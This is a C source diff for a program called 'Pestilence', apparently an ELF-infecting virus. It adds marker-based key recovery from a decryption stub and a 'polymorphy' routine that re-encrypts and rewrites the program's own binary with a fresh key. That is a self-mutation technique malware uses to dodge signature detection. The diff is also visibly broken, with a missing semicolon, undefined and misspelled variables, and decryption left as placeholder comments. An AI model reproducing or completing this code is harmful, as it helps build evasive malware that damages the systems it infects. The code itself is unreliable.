@@ -87,6 +87,70 @@ static bool write_output(t_pestilence *p, const char *path)
     syscall(SYS_close, fd);
     return true;
 }
+
+static bool get_marker_offset(const unsigned char *buffer, const size_t limit, const uint32_t marker, size_t *offset)
+{
+    bool found = false;
+    for(size_t k = 0; k + 16 <= limit; k++)
+    {
+        bool match = true;
+        for(int i = 0; i < 4; i++)
+        {
+            if(*(uint32_t *)(buffer + k + 4 * i) != marker)
+            {
+                match = false;
+                break;
+            }
+        }
+        if(match)
+        {
+            *offset = k;
+            found = true;
+            break;
+        }
+    }
+    return found;
+}
+
+static t_derived_key *recover_key(t_pestilence *p)
+{
+    Elf64_Ehdr *eh = (Elf64_Ehdr *)p->binary->buffer;
+    Elf64_Phdr *ph = (Elf64_Phdr *)(p->binary->buffer + eh->e_phoff);
+
+    off_t stub_off = -1;
+    for (int i = 0; i < eh->e_phnum; i++) {
+        if (ph[i].p_type == PT_LOAD && ph[i].p_vaddr == eh->e_entry) {
+            stub_off = ph[i].p_offset;
+            break;
+        }
+    }
+    if (stub_off < 0)
+        return NULL;
+
+    size_t key_off
+    size_t iv_off;
+    if (!get_marker_offset(stub_code64, stub_code_len64, KEY_MKR, &key_off))
+        return NULL;
+    if (!get_marker_offset(stub_code64, stub_code_len64, IV_MKR,  &iv_off))
+        return NULL;
+
+    t_derived_key *DK = malloc(sizeof(*DK));
+    if (!DK)
+        return NULL;
+    DK->key = malloc(16);
+    DK->iv  = malloc(16);
+    if (!DK->key || !DK->iv)
+    {
+        free(DK->key);
+        free(DK->iv);
+        free(DK);
+        return NULL;
+    }
+    ft_memcpy(DK->key, p->binary->buffer + stub_off + key_off, 16);
+    ft_memcpy(DK->iv,  p->binary->buffer + stub_off + iv_off,  16);
+
+    return DK;
+}
 /* ------------------------------------------------------------------------- */
 /* Pipelines                                                                 */
 /* ------------------------------------------------------------------------- */
@@ -142,5 +206,45 @@ int infects_script(t_binary *binary, char *full_path)
     free(str);
     if(!write_output(&p, full_path))
         return free_packer(&p, 1);
+    return free_packer(&p, 0);
+}
+
+int polymorphy(void)
+{
+    char *pestilence = "./Pestilence";
+
+    t_binary *binary = ft_calloc(1, sizeof(t_binary));
+    if(!binary)
+        return 1;
+    open_binary_in_memory(pestilence, binary);
+    if(!binary->buffer)
+        return 1;
+
+    t_pestilence p = {0};
+    p.binary = binary;
+    if(!elf64_parser(&p))
+        return free_packer(&p, 1);
+    t_derived_key* DK = recover_key(&p);
+    if (key != NULL)
+    {
+        // decrypt text
+        // decompress text
+        free(Dk->key);
+        free(Dk->iv);
+        free(Dk);
+    }
+    if(!compress_text64(&p))
+        return free_packer(&p, 1);
+    p.DK = genkey();
+    encrypt(p.blob, p.blob_size, p.DK.key, p.DK.iv);
+    if(!build_stub(&p, stub_code64, stub_code_len64))
+        return free_packer(&p, 1);
+    if(!assemble_output(&p))
+        return free_packer(&p, 1);
+    patch_elf64(&p);
+
+    if(!write_output(&p, pestilence))
+        return free_packer(&p, 1);
+    free_binary(binary);
     return free_packer(&p, 0);
 }
